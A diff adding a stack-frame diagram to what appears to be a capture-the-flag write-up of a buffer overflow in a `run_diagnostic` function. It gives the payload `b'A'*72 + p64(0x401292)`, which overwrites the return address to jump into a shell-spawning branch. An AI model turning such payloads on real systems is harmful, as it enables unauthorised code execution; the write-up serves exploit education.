@@ -36,6 +36,24 @@ read(STDIN_FILENO, op_id, 256);   // up to 256 bytes into a 64-byte buffer
 
 **→ Offset = 72.** (The later `strncpy`/`strncmp` do not hit `exit(1)` because `ctx.retries=3`, so we reach `leave;ret`.)
 
+### Stack diagram — frame of `run_diagnostic` at `read()`
+
+```
+               ┌─────────────────────────────────┐  high addr
+   rbp+0x08    │ return address            (8)    │ ◄── p64(0x401292)  → into maintenance_exec,
+               ├─────────────────────────────────┤        past the `code==0xdeadbeef` check
+   rbp+0x00    │ saved RBP                 (8)    │ ◄──┐ b"A"*72  (fills op_id + saved RBP)
+               ├─────────────────────────────────┤    │
+   rbp-0x40    │ op_id[64]                (64)    │ ◄──┘ read(…,256) writes up to 256B ▲
+               └─────────────────────────────────┘  low addr
+
+payload = b"A"*72 + p64(0x401292)
+```
+
+No canary and NX is irrelevant here (we reuse existing code), so the single
+overwritten return address is the whole exploit — it jumps *inside* the `if` block
+of `maintenance_exec`, which runs `setreuid` + `execl("/bin/sh")`.
+
 ---
 
 ## 3. Why `0x401292` and not `0x401276`
